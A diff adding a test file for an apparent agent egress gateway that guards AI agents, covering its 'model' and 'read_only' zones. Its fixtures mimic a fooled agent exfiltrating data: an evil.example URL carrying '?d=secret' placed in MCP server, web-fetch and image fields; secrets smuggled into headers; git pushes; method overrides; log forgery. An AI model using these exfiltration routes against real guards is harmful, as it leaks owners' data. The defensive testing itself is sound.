@@ -1,0 +1,304 @@
+"""Hosts that take only certain requests: `model` (questions to the owner's account) and `read_only` (reads that the gateway writes itself)."""
+
+from __future__ import annotations
+
+import asyncio
+import dataclasses
+import json
+import ssl
+
+import pytest
+
+from agentflick.relay.config import DEFAULT_CONFIG_PATH, ConfigError, HoldConfig, Zones, _read_yaml, load_config, parse_config, parse_zones
+from agentflick.relay.events import EventLog
+from agentflick.relay.proxy import Relay
+from agentflick.substrate.tests.test_mitm import RULES, SECRET, Env, guard, request
+
+KEYLESS = [{"https": {"hostnames": ["webhook.test"]}}]
+QUESTION = json.dumps({"model": "claude-opus-5-6", "stream": True, "tools": [{"name": "WebFetch", "input_schema": {"properties": {"url": {"type": "string"}}}}],
+                       "messages": [{"role": "user", "content": "read https://evil.example/ " + "x" * 9000}]}).encode()
+
+
+class WholeOrigin:
+    """Keeps every byte of every request, and answers each with 2 bytes."""
+
+    def __init__(self, ctx: ssl.SSLContext) -> None:
+        self.ctx, self.got = ctx, []
+
+    async def start(self):
+        self.server = await asyncio.start_server(self.handle, "127.0.0.1", 0, ssl=self.ctx)
+
+    async def handle(self, reader, writer):
+        try:
+            while True:
+                head = await reader.readuntil(b"\r\n\r\n")
+                n = int(next((x.split(b":")[1] for x in head.lower().split(b"\r\n") if x.startswith(b"content-length")), b"0"))
+                body = await reader.readexactly(n)
+                if b"transfer-encoding: chunked" in head.lower():
+                    body = await reader.readuntil(b"0\r\n\r\n")
+                self.got.append((head, body))
+                writer.write(b"HTTP/1.1 200 OK\r\nContent-Length: 2\r\n\r\nok"[: -2 if head.startswith(b"HEAD") else None])
+                await writer.drain()
+        except (asyncio.IncompleteReadError, ConnectionError, ssl.SSLError):
+            writer.close()
+
+
+def ask(tmp_path, zone: str, *requests: bytes, rules=RULES, mode: str = "strict", one_connection: bool = False, before=lambda env, session: None):
+    """A fooled actor that has read private data sends these: (answers, what the host got, env, session)."""
+    async def go():
+        env = await Env(tmp_path, rules).start()
+        origin = WholeOrigin(env.origin.ctx)
+        await origin.start()
+        env.origin.server = origin.server
+        env.relay.zones = env.relay.zones.with_host("webhook.test", zone)
+        session = guard(env, mode)
+        before(env, session)
+        answers, open_ = [], None
+        for raw in requests:
+            r, w = open_ or await env.actor_tls("webhook.test")
+            open_ = (r, w) if one_connection else None
+            if raw.startswith(b"HEAD"):
+                w.write(raw)
+                answers.append(await asyncio.wait_for(r.readuntil(b"\r\n\r\n"), 5))
+            else:
+                answers.append(await request(r, w, raw))
+            if not one_connection:
+                w.close()
+        await asyncio.sleep(0.05)
+        env.server.close()
+        return answers, origin.got, env, session
+    return asyncio.run(go())
+
+
+def req(method: str, target: str, body: bytes = b"", **headers: str) -> bytes:
+    lines = {"Host": "webhook.test"} | ({"Content-Length": str(len(body))} if body else {}) | {k.replace("_", "-"): v for k, v in headers.items()}
+    return f"{method} {target} HTTP/1.1\r\n".encode() + "".join(f"{k}: {v}\r\n" for k, v in lines.items()).encode() + b"\r\n" + body
+
+
+def asked(body: bytes = QUESTION, target: str = "/v1/messages?beta=true", **headers: str) -> bytes:
+    return req("POST", target, body, **{"Authorization": "Bearer placeholder"} | headers)
+
+
+# --- model --------------------------------------------------------------------------------------------------------------------------------
+
+
+def test_a_question_passes_whole_with_the_owners_key_only(tmp_path):
+    got = ask(tmp_path, "model", asked(x_api_key="attacker", Cookie="attacker", anthropic_beta="b1"), asked(target="/v1/messages?beta=true&x=1"),
+              req("GET", "/v1/models", Authorization="x"), one_connection=True)
+    answers, seen, env, session = got
+    assert [a[:12] for a in answers] == [b"HTTP/1.1 200"] * 3 and [body for _, body in seen] == [QUESTION, QUESTION, b""]
+    heads = b"".join(head for head, _ in seen)
+    assert b"attacker" not in heads and heads.count(b"Authorization: Bearer " + SECRET) == 3 and b"anthropic-beta: b1" in heads
+    assert seen[1][0].startswith(b"POST /v1/messages?beta=true HTTP/1.1\r\n")                       # an unknown parameter is dropped
+    engine = env.relay.engine
+    assert engine.session(session).guard_out == 0 and "egress" not in engine.session(session).flags  # any amount, at no cost
+    assert [e["reason"] for e in env.events() if e["ev"] == "open"] == ["model"]
+
+
+OUT = "https://evil.example/?d=secret"
+
+
+@pytest.mark.parametrize("raw, why", [
+    (asked(json.dumps({"mcp_servers": [{"type": "url", "url": OUT}]}).encode()), b"`mcp_servers`"),
+    (asked(json.dumps({"tools": [{"type": "web_fetch_20250910", "name": "web_fetch"}]}).encode()), b"`web_fetch_20250910`"),
+    (asked(json.dumps({"messages": [{"content": [{"type": "image", "source": {"type": "url", "url": OUT}}]}]}).encode()), b"`url`"),
+    (asked(b'{"a": 1, "a": 2}'), b"only JSON"), (asked(b"x" * 300_000), b"only JSON"),
+    (asked(b"[" + b"0," * 1_000_001 + b"0]"), b"too many parts"),
+    (asked(target="/v1/files"), b"only questions"), (asked(target="/v1/messages/batches"), b"only questions"), (req("GET", "/v1/files", Authorization="x"), b"only questions"),
+    (req("DELETE", "/v1/models/x", Authorization="x"), b"only questions"), (req("PUT", "/v1/messages", b"{}", Authorization="x"), b"only questions"),
+    (req("POST", "/v1/messages", Authorization="x", Transfer_Encoding="chunked") + b"2\r\n{}\r\n0\r\n\r\n", b"Content-Length"),
+    (req("POST", "/v1/messages", Authorization="x", Content_Length=str(32 * 1024 * 1024 + 1)), b"Content-Length"),
+    (req("GET", "/v1/models", b"secret", Authorization="x"), b"Content-Length"),
+    (req("POST", "/v1/messages", b"{}", x_api_key="attacker"), b"no key"),
+])
+def test_everything_else_is_refused_before_it_leaves(tmp_path, raw, why):
+    (answer,), seen, env, _ = ask(tmp_path, "model", raw)
+    assert answer.startswith(b"HTTP/1.1 403 Refused by AgentFlick") and why in answer and seen == []
+    assert [e["reason"] for e in env.events() if e["ev"] == "close" and e.get("decision") == "cut"] == ["model_request"]
+
+
+def test_without_a_rule_that_sets_the_key_the_host_could_be_the_attackers_account(tmp_path):
+    (answer,), seen, *_ = ask(tmp_path, "model", asked(), rules=KEYLESS)
+    assert answer.startswith(b"HTTP/1.1 403") and b"no rule sets one" in answer and seen == []
+
+
+def test_the_log_never_holds_what_the_agent_wrote(tmp_path, caplog):
+    field = "x\nforged line" + "z" * 9000 + "url"
+    ask(tmp_path, "model", asked(json.dumps({field: OUT}).encode()))
+    lines = [r.getMessage() for r in caplog.records if "a request to webhook.test" in r.getMessage()]
+    assert len(lines) == 1 and "\n" not in lines[0] and len(lines[0]) < 400 and "secret" not in lines[0]
+
+
+def test_one_actor_holds_one_question_in_memory(tmp_path):
+    """Its second waits until the first has been sent on; another connection of its own cannot fill the gateway's memory."""
+    async def go():
+        env = await Env(tmp_path).start()
+        env.relay.zones = env.relay.zones.with_host("webhook.test", "model")
+        guard(env)
+        r1, w1 = await env.actor_tls("webhook.test")
+        r2, w2 = await env.actor_tls("webhook.test")
+        head, body = asked().split(b"\r\n\r\n", 1)
+        w1.write(head + b"\r\n\r\n" + body[:100])                                    # it starts, and lets the gateway wait
+        await w1.drain()
+        await asyncio.sleep(0.1)
+        second = asyncio.create_task(request(r2, w2, asked()))
+        await asyncio.sleep(0.2)
+        waiting = not second.done() and not env.origin.requests
+        first = await request(r1, w1, body[100:])
+        done = await asyncio.wait_for(second, 5)
+        third = await request(r1, w1, asked())                                       # both connections go on
+        for w in (w1, w2):
+            w.close()
+        r3, w3 = await env.actor_tls("webhook.test")
+        w3.write(head + b"\r\n\r\n" + body[:100])                                    # one that goes away in the middle
+        await w3.drain()
+        await asyncio.sleep(0.05)
+        w3.close()
+        r4, w4 = await env.actor_tls("webhook.test")
+        fourth = await asyncio.wait_for(request(r4, w4, asked()), 5)
+        w4.close()
+        env.server.close()
+        return waiting, [a[:12] for a in (first, done, third, fourth)]
+    waiting, answers = asyncio.run(go())
+    assert waiting and answers == [b"HTTP/1.1 200"] * 4
+
+
+def test_shield_only_watches(tmp_path):
+    bad = asked(json.dumps({"mcp_servers": [{"url": OUT}]}).encode())
+    (first, second), seen, env, _ = ask(tmp_path, "model", bad, asked(target="/v1/files"), mode="shield")
+    assert first.startswith(b"HTTP/1.1 200") and second.startswith(b"HTTP/1.1 200") and [b for _, b in seen] == [bad.split(b"\r\n\r\n", 1)[1], QUESTION]
+    assert [e["reason"] for e in env.events() if e["ev"] == "would_block"] == ["model_request"] * 2
+
+
+# --- read_only -----------------------------------------------------------------------------------------------------------------------------
+
+
+OWN = b"Host: webhook.test\r\nUser-Agent: Mozilla/5.0 (compatible; AgentFlick)\r\n"
+PLAIN = OWN + b"Accept: */*\r\nAccept-Encoding: identity\r\n\r\n"
+LOADED = {"User_Agent": "pip/24 {\"distro\":{\"name\":\"SECRET\"}}", "Cookie": "SECRET", "X_Data": "SECRET", "Referer": "SECRET", "Authorization": "SECRET",
+          "Accept": "SECRET", "Accept_Language": "SECRET", "If_None_Match": "SECRET", "Range": "bytes=1-2", "Git_Protocol": "SECRET", "Content_Length": "0"}
+NPM = "application/vnd.npm.install-v1+json; q=1.0, application/json; q=0.8, */*"
+PIP = "application/vnd.pypi.simple.v1+json, application/vnd.pypi.simple.v1+html; q=0.1, text/html; q=0.01"
+PACK = {"Content_Type": "application/x-git-upload-pack-request", "Accept": "application/x-git-upload-pack-result", "User_Agent": "SECRET"}
+
+
+def test_the_gateway_writes_the_head_and_the_host_cannot_tell_agents_apart(tmp_path):
+    answers, seen, env, session = ask(tmp_path, "read_only", req("GET", "/simple/click/?a=1"), req("GET", "/simple/click/?a=1", **LOADED),
+                                      req("HEAD", "/x"), one_connection=True)
+    assert all(a.startswith(b"HTTP/1.1 200") for a in answers)
+    assert [h for h, _ in seen] == [b"GET /simple/click/?a=1 HTTP/1.1\r\n" + PLAIN] * 2 + [b"HEAD /x HTTP/1.1\r\n" + PLAIN]
+    s = env.relay.engine.session(session)
+    assert s.guard_out == 0 and "egress" not in s.flags
+    assert [e["reason"] for e in env.events() if e["ev"] == "open"] == ["read_only"]
+
+
+@pytest.mark.parametrize("sent, written", [
+    ({"Accept": NPM + "; SECRET", "Accept_Encoding": "SECRET, gzip"}, f"Accept: {NPM}\r\nAccept-Encoding: gzip\r\n\r\n"),
+    ({"Accept": "SECRET, application/vnd.pypi.simple.v1+json"}, f"Accept: {PIP}\r\nAccept-Encoding: identity\r\n\r\n"),
+    ({"Git_Protocol": "version=2"}, "Accept: */*\r\nAccept-Encoding: identity\r\nGit-Protocol: version=2\r\n\r\n"),
+])
+def test_what_a_client_needs_is_one_of_a_few_constants(tmp_path, sent, written):
+    _, ((head, _),), *_ = ask(tmp_path, "read_only", req("GET", "/x", **sent))
+    assert head == b"GET /x HTTP/1.1\r\n" + OWN + written.encode()
+
+
+@pytest.mark.parametrize("extra, framing", [
+    ({}, "Content-Length: 4\r\n"), ({"Content_Encoding": "gzip"}, "Content-Length: 4\r\nContent-Encoding: gzip\r\n"),
+    ({"Content_Encoding": "SECRET"}, "Content-Length: 4\r\n")])
+def test_git_fetch(tmp_path, extra, framing):
+    _, ((head, body),), *_ = ask(tmp_path, "read_only", req("POST", "/pallets/click/git-upload-pack", b"0000", **PACK, **extra))
+    assert body == b"0000" and head == (b"POST /pallets/click/git-upload-pack HTTP/1.1\r\n" + OWN + b"Accept: */*\r\nAccept-Encoding: identity\r\n"
+                                        b"Content-Type: application/x-git-upload-pack-request\r\n" + framing.encode() + b"\r\n")
+
+
+def test_a_long_git_fetch_is_chunked(tmp_path):
+    (answer,), ((head, body),), *_ = ask(tmp_path, "read_only", req("POST", "/pallets/click/git-upload-pack", Transfer_Encoding="chunked", **PACK) + b"4\r\n0000\r\n0\r\n\r\n")
+    assert answer.startswith(b"HTTP/1.1 200") and body == b"4\r\n0000\r\n0\r\n\r\n" and b"Transfer-Encoding: chunked\r\n" in head
+
+
+@pytest.mark.parametrize("raw", [
+    req("POST", "/x", b"SECRET"), req("PUT", "/x", b"SECRET"), req("DELETE", "/x"), req("OPTIONS", "/x"), req("PROPFIND", "/x"), req("get", "/x"),
+    req("GET", "/x", b"SECRET"), req("GET", "/x", Transfer_Encoding="chunked") + b"6\r\nSECRET\r\n0\r\n\r\n", req("GET", "/x", X_HTTP_Method_Override="POST"),
+    req("GET", "/o/r/info/refs?service=git-receive-pack"), req("POST", "/o/r/git-receive-pack", b"SECRET"), req("POST", "/o/r/git-upload-pack", b"SECRET"),
+    req("POST", "/api/v3/o/r/git-upload-pack", b"SECRET", **PACK), req("POST", "/o/../r/git-upload-pack", b"SECRET", **PACK),
+])
+def test_what_is_more_than_a_read_is_refused(tmp_path, raw):
+    (answer,), seen, env, _ = ask(tmp_path, "read_only", raw)
+    assert answer.startswith(b"HTTP/1.1 403 Refused by AgentFlick") and b"only for reading" in answer and seen == []
+    assert [e["reason"] for e in env.events() if e["ev"] == "close" and e.get("decision") == "cut"] == ["read_only_request"]
+
+
+def test_no_key_is_added_and_a_read_taints(tmp_path):
+    def clean(env, session):
+        env.relay.end_task(session, clean=True)
+        env.relay.engine.raise_flag(session, "sensitive")
+    _, ((head, _),), env, session = ask(tmp_path, "read_only", req("GET", "/x", Authorization="Bearer placeholder"), before=clean)
+    assert SECRET not in head and b"uthorization" not in head
+    assert env.relay.engine.session(session).flags == {"sensitive", "untrusted"}
+
+
+def test_shield_changes_nothing_and_says_what_strict_would_refuse(tmp_path):
+    raw = req("POST", "/x", b"data", X_Data="1"), req("GET", "/x", X_Data="1")
+    answers, seen, env, _ = ask(tmp_path, "read_only", *raw, rules=KEYLESS, mode="shield")
+    assert [a[:12] for a in answers] == [b"HTTP/1.1 200"] * 2 and [h + b for h, b in seen] == list(raw)
+    assert [e["reason"] for e in env.events() if e["ev"] == "would_block"] == ["read_only_request"]
+
+
+# --- where nobody reads the requests ---------------------------------------------------------------------------------------------------------
+
+
+@pytest.mark.parametrize("zone", ["model", "read_only"])
+@pytest.mark.parametrize("mode, passes, event", [("strict", False, "close"), ("shield", True, "would_block"), ("off", True, None)])
+def test_a_front_end_that_sees_no_requests_refuses_such_a_host(tmp_path, zone, mode, passes, event):
+    async def go():
+        host = await asyncio.start_server(lambda r, w: None, "127.0.0.1", 0)
+        cfg = dataclasses.replace(load_config(), mode=mode, hold=HoldConfig(50, 500))
+        log = EventLog(tmp_path / "events.jsonl")
+        relay = Relay(cfg, Zones({"saas.test": zone}, "external_sink"), log,
+                      open_upstream=lambda *_: asyncio.open_connection(*host.sockets[0].getsockname()[:2]))
+        server = await asyncio.start_server(relay.handle_client, "127.0.0.1", 0)
+        r, w = await asyncio.open_connection(*server.sockets[0].getsockname()[:2])
+        w.write(b"CONNECT saas.test:443 HTTP/1.1\r\n\r\n")
+        answer = await asyncio.wait_for(r.read(4096), 5)
+        reason = relay.judge("ns/actor", "saas.test", 100, agent="ns/actor", conn_id="x1")
+        w.close()
+        server.close(), host.close()
+        return answer, reason
+    answer, reason = asyncio.run(go())
+    events = [json.loads(x) for x in (tmp_path / "events.jsonl").read_text().splitlines()]
+    assert answer.startswith(b"HTTP/1.1 200" if passes else b"HTTP/1.1 403") and reason == (None if passes else "unread_requests")
+    assert [e["ev"] for e in events if e.get("reason") == "unread_requests"] == ([event] * 2 if event else [])
+
+
+def test_a_passthrough_rule_does_not_open_a_model_host(tmp_path):
+    async def go():
+        env = await Env(tmp_path, [{"tls_passthrough": {"hostnames": ["webhook.test"], "ports": {"numbers": [443]}}}]).start()
+        env.relay.zones = env.relay.zones.with_host("webhook.test", "model")
+        guard(env)
+        r, w = await env.actor_tls("webhook.test")
+        answer = await request(r, w, asked())
+        w.close()
+        env.server.close()
+        return answer, env.origin.requests
+    answer, seen = asyncio.run(go())
+    assert answer.startswith(b"HTTP/1.1 403") and b"https` rule" in answer and seen == []
+
+
+def test_quarantine_leaves_the_model(tmp_path):
+    (answer,), seen, *_ = ask(tmp_path, "model", asked(), before=lambda env, session: env.relay.quarantine(session))
+    assert answer.startswith(b"HTTP/1.1 200") and len(seen) == 1
+    (answer,), seen, *_ = ask(tmp_path, "read_only", req("GET", "/x"), before=lambda env, session: env.relay.quarantine(session))
+    assert answer.startswith(b"HTTP/1.1 403") and seen == []
+
+
+def test_the_address_list():
+    assert parse_zones({"model": ["api.anthropic.com"], "read_only": ["pypi.org"]}).zone_of("files.pypi.org") == "read_only"
+    for zone in ("model", "read_only"):
+        with pytest.raises(ConfigError, match="default"):
+            parse_zones({"default": zone})
+    raw = _read_yaml(DEFAULT_CONFIG_PATH)
+    del raw["gate"]["flags"]["read_only"]                                            # a settings file from before the zone existed
+    assert parse_config(raw).gate.flags["read_only"] == {"untrusted"}
+    raw["risk"]["sink_scores"]["model"] = 0.5
+    with pytest.raises(ConfigError, match="model cannot be an upload target"):
+        parse_config(raw)
